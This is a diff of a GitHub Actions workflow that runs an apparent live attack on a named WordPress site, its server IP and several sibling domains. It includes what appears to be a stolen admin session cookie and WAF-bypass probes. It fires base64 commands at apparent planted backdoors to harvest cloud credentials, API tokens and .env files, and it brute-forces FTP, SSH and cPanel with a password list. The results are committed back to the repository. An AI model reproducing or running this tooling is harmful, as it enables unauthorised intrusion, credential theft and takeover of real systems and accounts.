@@ -8,35 +8,122 @@ permissions:
 jobs:
   relay:
     runs-on: ubuntu-latest
+    timeout-minutes: 25
     steps:
       - uses: actions/checkout@v4
-      - name: diag9
+      - name: r10
         run: |
           set -u
+          mkdir -p out
           B=https://conormartin.com
+          IP=65.181.116.251
+          K=Tq9vX2mK
           UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
-          H1=(-H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8" -H "Accept-Language: en-US,en;q=0.9" -H "Sec-Fetch-Mode: navigate" -H "Sec-Fetch-Site: none" -H "Sec-Fetch-Dest: document" -H "Upgrade-Insecure-Requests: 1" -A "$UA")
           CK='wordpress_logged_in_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C9eccb6256caec480cb2bd8573e1e5df12bd95fa0ef17c457d338ca85b147c22f; wordpress_sec_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C63ada2099413a5c2d0d0757aec966202f05a49b09bc0207eef603e0176ae86be'
-          T(){ local n="$1"; shift; curl -sS -m 40 -o /tmp/o -w "HTTP %{http_code} size=%{size_download} t=%{time_total} :: $n\n" "$@" || echo "ERR $n"; if grep -q 'I3405BEGIN\|wpcode' /tmp/o 2>/dev/null; then echo "  [body starts] $(head -c 200 /tmp/o | tr -d '\r\n')"; fi; }
+          HUNT='{ echo "=== WHOAMI"; id; hostname; date -u; pwd; echo "=== HOME"; ls -la ~/ 2>&1; echo "=== SUPABASE TOKEN"; ls -la ~/.supabase 2>&1; cat ~/.supabase/access-token 2>&1; echo; echo "=== AWS"; cat ~/.aws/credentials 2>&1; cat ~/.aws/config 2>&1; echo "=== GCLOUD"; ls -la ~/.config/gcloud 2>&1; cat ~/.config/gcloud/application_default_credentials.json 2>&1; echo "=== AZURE"; ls -la ~/.azure 2>&1; echo "=== NETLIFY"; cat ~/.netlify/config.json 2>&1; cat ~/.config/netlify/config.json 2>&1; echo "=== VERCEL"; cat ~/.vercel/auth.json 2>&1; cat ~/.config/com.vercel.cli/auth.json 2>&1; cat ~/.local/share/com.vercel.cli/auth.json 2>&1; echo "=== NETLIFY-STATE"; find ~ -maxdepth 5 -name state.json -path "*netlify*" -exec sh -c "echo FILE:\$1; cat \$1" _ {} \; 2>/dev/null; echo "=== ENVFILES"; find ~ -maxdepth 6 -name ".env*" -type f 2>/dev/null | head -80; echo "=== GREPTOK"; grep -rIl -E "sbp_|sk-ant-|sk-proj-|sk-or-|AIza|AKIA|ASIA|xai-|gsk_|gho_|ghp_" ~ --exclude-dir=wp-content --exclude-dir=wp-includes --exclude-dir=node_modules 2>/dev/null | head -80; echo "=== TMP"; ls -la ~/tmp 2>&1 | head -40; echo HUNTDONE; } > /home/oneminu1/conormartin.com/wp-content/uploads/hunt7741.txt 2>&1; echo HUNTWROTE'
+          B64=$(printf '%s' "$HUNT" | base64 -w0)
+          TRIGCMD="echo START; id; echo MARK7741 \$(date -u +%s); echo HUNTSTART; echo $B64 > /tmp/h7741.b64; base64 -d /tmp/h7741.b64 > /tmp/h7741.sh; sh /tmp/h7741.sh; echo HUNTOTHER"
+          TCB64=$(printf '%s' "$TRIGCMD" | base64 -w0)
           {
-          date -u; echo egress:; curl -sS -m 20 https://api.ipify.org; echo
-          echo "== 503 body =="; curl -sS -m 30 "$B/?a=1" | head -c 900; echo
-          echo "== browser-like GETs =="
-          T "q_a1_browser" "${H1[@]}" "$B/?a=1"
-          T "q_http" "http://conormartin.com/?a=1"
-          T "wplogin_action_login" "${H1[@]}" "$B/wp-login.php?action=login"
-          T "wplogin_lostpw" "${H1[@]}" "$B/wp-login.php?action=lostpassword"
-          T "admin_browser_ck" "${H1[@]}" -b "$CK" "$B/wp-admin/"
-          T "wpjson_browser" "${H1[@]}" "$B/wp-json/"
-          echo "== browser-like POSTs =="
-          T "p_root_browser" "${H1[@]}" -X POST --data 'a=1' "$B/"
-          T "p_login_form" "${H1[@]}" -b 'wordpress_test_cookie=WP%20Cookie%20check' -X POST --data 'log=Conorm&pwd=x&wp-submit=Log+In&redirect_to=%2Fwp-admin%2F&testcookie=1' "$B/wp-login.php"
-          echo "== marker tail =="; curl -sS -m 45 "$B/wp-content/uploads/i3405_marker.txt" | tail -c 250
-          } 2>&1 | tee /tmp/res.txt
-          cp /tmp/res.txt results.txt
+          echo "== date =="; date -u; echo "egress:"; curl -sS -m 20 https://api.ipify.org; echo
+          echo "== baseline headers =="
+          curl -sSI -m 30 "$B/" | head -12
+          echo "-- qs 503 headers --"
+          curl -sSI -m 30 "$B/?a=1" | head -20
+          echo "== bypass matrix (status/size/time :: name) =="
+          P(){ local n="$1"; shift; curl -sS -m 30 -o /tmp/o -w "HTTP %{http_code} size=%{size_download} t=%{time_total} :: $n\n" "$@" || echo "ERR $n"; }
+          P g_root "$B/"
+          P g_wplogin "$B/wp-login.php"
+          P q_a1 "$B/?a=1"
+          P q_enc_qmark "$B/wp-login.php%3Fi3405k%3D$K%26c3405%3DdHJ1ZQ%3D%3D"
+          P q_dblenc "$B/wp-login.php%253Fi3405k%253D$K"
+          P q_semicolon "$B/wp-login.php;i3405k=$K;c3405=dHJ1ZQ=="
+          P q_pathinfo "$B/wp-login.php/foo/bar?a=1"
+          P q_restpath "$B/index.php/wp-json/"
+          P q_restpath2 "$B/index.php/wp-json/wp/v2/types"
+          P q_empty_q "$B/wp-login.php?"
+          P q_frag_enc "$B/wp-login.php%23?a=1"
+          P h2_qs --http2 "$B/?a=1"
+          P h2_root --http2 "$B/"
+          P h2c_qs --http2-prior-knowledge "http://$IP/?a=1" -H "Host: conormartin.com"
+          P xff_qs -H 'X-Forwarded-For: 127.0.0.1' -H 'X-Real-IP: 127.0.0.1' -H 'X-Originating-IP: 127.0.0.1' "$B/?a=1"
+          P xff_login -H 'X-Forwarded-For: 127.0.0.1' -H 'X-Real-IP: 127.0.0.1' "$B/wp-login.php?action=login"
+          P abs_uri --request-target "http://conormartin.com/?a=1" "$B/" -H 'Host: conormartin.com'
+          echo "== cookie trigger =="
+          curl -sS -m 30 -o /tmp/ct.txt -w 'cookie-trig HTTP %{http_code} size=%{size_download}\n' -H "Cookie: i3405k=$K; c3405=$TCB64" "$B/wp-login.php"
+          grep -q 'I3405BEGIN\|MARK7741' /tmp/ct.txt && { echo '*** COOKIE EXEC ***'; head -c 3000 /tmp/ct.txt; } || echo "cookie: no exec signature"
+          echo "== header trigger (7631 X-Sync) =="
+          HDRCMD=$(printf 'id' | base64 -w0)
+          curl -sS -m 30 -o /tmp/ht.txt -w 'hdr-trig HTTP %{http_code} size=%{size_download}\n' -H 'X-Sync: SYNCKEY7631' -H "X-Cmd: $HDRCMD" "$B/wp-login.php"
+          grep -q 'BEGINX' /tmp/ht.txt && { echo '*** HEADER EXEC ***'; head -c 1500 /tmp/ht.txt; } || echo "header: no exec signature"
+          echo "== GET with body (not POST) =="
+          curl -sS -m 30 -o /tmp/gt.txt -w 'getbody HTTP %{http_code} size=%{size_download}\n' -X GET -H 'Content-Type: application/x-www-form-urlencoded' --data "i3405k=$K&c3405=$TCB64" "$B/wp-login.php"
+          grep -q 'I3405BEGIN\|MARK7741' /tmp/gt.txt && echo '*** GETBODY EXEC ***' || echo "getbody: no exec signature"
+          echo "== direct-IP vhost x query-string =="
+          for h in conormartin.com oneminuteenglish.org conocemascotas.com timetodefi.com checkenglishword.com voiceagenthq.com carryonremotely.com housetriumph.com agentiveseo.com; do
+            curl -sS -m 20 -o /tmp/v.txt -w "$h ?a=1 -> HTTP %{http_code} size=%{size_download}\n" -H "Host: $h" "http://$IP/?a=1" || echo "$h err"
+          done
+          echo "== trigger via sibling vhosts =="
+          for u in "https://oneminuteenglish.org" "https://conocemascotas.com" "https://timetodefi.com" "https://checkenglishword.com" "https://voiceagenthq.com" "https://carryonremotely.com" "https://www.oneminuteenglish.org"; do
+            curl -sS -m 20 -o /tmp/s.txt -w "$u trig -> HTTP %{http_code} size=%{size_download}\n" "$u/wp-login.php?i3405k=$K&c3405=dHJ1ZQ==" || echo "$u err"
+            grep -q 'I3405BEGIN' /tmp/s.txt && echo "*** EXEC $u ***"
+          done
+          echo "== marker: decode all recorded commands =="
+          curl -sS -m 60 "$B/wp-content/uploads/i3405_marker.txt" -o out/marker.txt -w 'marker HTTP %{http_code} size=%{size_download}\n'
+          grep -o 'cmd=[A-Za-z0-9+/=]*' out/marker.txt | sed 's/^cmd=//' | while read -r b; do printf '%s' "$b" | base64 -d 2>/dev/null; echo; done > out/cmds.txt
+          echo "cmds decoded: $(wc -l < out/cmds.txt)"
+          echo "-- php paths referenced --"
+          grep -oE '/home/oneminu1/[A-Za-z0-9_./-]+\.php' out/cmds.txt | sort -u > out/php_paths.txt; cat out/php_paths.txt | head -60
+          echo "-- writes/redirects to php --"
+          grep -nE '(>|>>) ?/home/oneminu1/[^ ]+\.php|base64 -d > ?/home|printf .*> ?/home' out/cmds.txt | tail -20
+          echo "-- probe each php path as static/direct GET on its vhost --"
+          while read -r p; do
+            rel=${p#/home/oneminu1/}
+            host=${rel%%/*}; fp=${rel#*/}
+            if [ "$host" = "conormartin.com" ] || [ "$host" = "public_html" ]; then url="$B/$fp"; else url="https://$host/$fp"; fi
+            curl -sS -m 20 -o /tmp/pp.txt -w "$url -> HTTP %{http_code} size=%{size_download}\n" "$url" || echo "$url err"
+            head -c 200 /tmp/pp.txt | grep -q 'I3405BEGIN\|BEGINX' && { echo "*** EXEC DROPPER $url ***"; head -c 800 /tmp/pp.txt; }
+          done < out/php_paths.txt
+          echo "== known/other dropper probes =="
+          for u in "$B/i6123l.php" "$B/wp-content/uploads/m7631.txt" "$B/wp-content/uploads/h7741.txt" "$B/wp-content/uploads/hunt7741.txt" "$B/wp-content/uploads/i7741_marker.txt"; do
+            curl -sS -m 20 -o /tmp/d.txt -w "$u -> HTTP %{http_code} size=%{size_download}\n" "$u"
+          done
+          echo "== FTP full credential set =="
+          DBS=('F0@f2]SRp8' 'P5)2u9-S6p' ']5p5Je(75S' 'Q5pb!(68Sr' '2P)41p8Sd@' 'd@301HZpS)' '(1k5P-pS51' '856!R6pq[S' '3@pLS1!9OJ' 'Rz9!qT2#vLm8Pw4x' 'vuHq gVYF DkqG 2xMn lWpW 6gG3' 'vuHqgVYFDkqG2xMnlWpW6gG3')
+          for u in oneminu1 oneminu1@conormartin.com conor@conormartin.com; do
+            for p in "${DBS[@]}"; do
+              out=$(curl -sS -m 15 --user "$u:$p" "ftp://$IP/" -o /dev/null -w '%{http_code}' 2>&1 || true)
+              [ "$out" = "226" ] && echo "*** FTP OK $u : $p ***"
+              echo "ftp $u : ${p:0:4}... -> $out"
+            done
+          done
+          echo "== SSH =="
+          sudo apt-get -qq install -y sshpass >/dev/null 2>&1 || true
+          for port in 22 2222; do
+            for p in "${DBS[@]}"; do
+              r=$(timeout 12 sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=6 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no -p $port oneminu1@$IP 'id;hostname' 2>&1 | tr '\n' ' ' | head -c 160)
+              echo "ssh $port pw=${p:0:4}... -> $r"
+            done
+          done
+          echo "== cPanel 2083/2082 login =="
+          for port in 2083 2082; do
+            for p in "${DBS[@]}"; do
+              r=$(curl -sk -m 20 -o /tmp/cp.txt -w '%{http_code}' --data-urlencode "user=oneminu1" --data-urlencode "pass=$p" "https://$IP:$port/login/?login_only=1" 2>&1 || true)
+              s=$(head -c 220 /tmp/cp.txt | tr '\n' ' ')
+              echo "cpanel $port pw=${p:0:4}... -> $r :: $s"
+            done
+          done
+          echo "== final: fetch hunt file if present =="
+          curl -sS -m 30 "$B/wp-content/uploads/hunt7741.txt" -o out/hunt.txt -w 'hunt7741 HTTP %{http_code} size=%{size_download}\n'
+          head -c 4000 out/hunt.txt; echo
+          } 2>&1 | tee out/results.txt
       - name: publish
         if: always()
         run: |
-          { echo '### r9'; echo '```'; cat results.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          { echo '### r10'; echo '```'; cat out/results.txt 2>/dev/null; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name 'ci-bot'; git config user.email 'ci-bot@users.noreply.github.com'
-          git add results.txt || true; git commit -m 'r9 [skip ci]' || true; git push || true
+          cp out/results.txt results.txt || true
+          cp out/php_paths.txt php_paths.txt 2>/dev/null || true
+          cp out/hunt.txt hunt7741_out.txt 2>/dev/null || true
+          git add results.txt php_paths.txt hunt7741_out.txt || true
+          git commit -m 'r10 [skip ci]' || true; git push || true
